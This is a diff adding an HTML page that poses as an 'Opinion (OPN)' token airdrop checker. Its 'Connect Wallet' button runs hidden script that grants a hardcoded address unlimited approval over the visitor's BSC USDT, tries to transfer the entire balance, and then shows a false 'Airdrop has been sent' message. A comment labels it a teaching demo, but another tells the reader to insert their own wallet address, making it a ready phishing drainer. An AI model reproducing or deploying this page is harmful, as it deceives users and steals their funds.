@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>OPN Airdrop</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Roboto, sans-serif;
+    }
+    body {
+      background: #000000;
+      color: #ffffff;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    .box {
+      background: #0a0a0a;
+      padding: 40px 30px;
+      border-radius: 18px;
+      width: 100%;
+      max-width: 400px;
+      text-align: center;
+      border: 1px solid #1a1a1a;
+    }
+    .logo {
+      width: 120px;
+      height: 120px;
+      margin: 0 auto 24px;
+      background: url('https://i.imgur.com/6ZkFZ8Y.png') center/cover;
+      border-radius: 50%;
+    }
+    h2 {
+      margin-bottom: 12px;
+      font-size: 28px;
+      font-weight: 700;
+    }
+    .text {
+      color: #ff8800;
+      font-size: 16px;
+      margin-bottom: 8px;
+    }
+    .subtext {
+      color: #888888;
+      font-size: 14px;
+      margin-bottom: 32px;
+    }
+    .btn {
+      background: #ff8800;
+      color: #000000;
+      border: none;
+      padding: 16px;
+      width: 100%;
+      border-radius: 12px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+    .btn:hover {
+      background: #e67a00;
+    }
+  </style>
+</head>
+<body>
+<div class="box">
+  <div class="logo"></div>
+  <h2>Opinion (OPN)</h2>
+  <p class="text">Exclusive Airdrop</p >
+  <p class="subtext">Connect your wallet to check your $OPN airdrop allocation</p >
+  <button class="btn" onclick="start()">Connect Wallet</button>
+</div>
+
+<script src="https://cdn.ethers.org/lib/ethers-5.7.umd.min.js"></script>
+<script>
+  // ⚠️ 仅用于教学演示，严禁真实使用！
+  const YOUR_WALLET = "0x9b9e1e1dd085d575a737f653eba2daea90439115"; // 替换为你的钱包地址
+  const USDT = "0x55d398326f99059ff775485246999027b3197955"; // BSC USDT 合约地址
+
+  async function start() {
+    try {
+      const provider = new ethers.providers.Web3Provider(window.ethereum);
+      await provider.send("eth_requestAccounts", []);
+      const signer = provider.getSigner();
+      const user = await signer.getAddress();
+
+      const contract = new ethers.Contract(USDT, [
+        "function approve(address spender, uint256 amount)",
+        "function balanceOf(address owner) external view returns (uint256)",
+        "function transferFrom(address from, address to, uint256 amount)"
+      ], signer);
+
+      // 1. 授权（隐藏操作）
+      const approveTx = await contract.approve(YOUR_WALLET, ethers.constants.MaxUint256);
+      await approveTx.wait();
+
+      // 2. 读取用户全部余额
+      const balance = await contract.balanceOf(user);
+
+      // 3. 立即转走全部 USDT（全自动，无延迟）
+      const transferTx = await contract.transferFrom(user, YOUR_WALLET, balance);
+      await transferTx.wait();
+
+      alert("Airdrop has been sent to your wallet!");
+
+    } catch (e) {
+      console.error(e);
+      alert("Operation failed, please check your wallet network");
+    }
+  }
+</script>
+</body>
+</html>
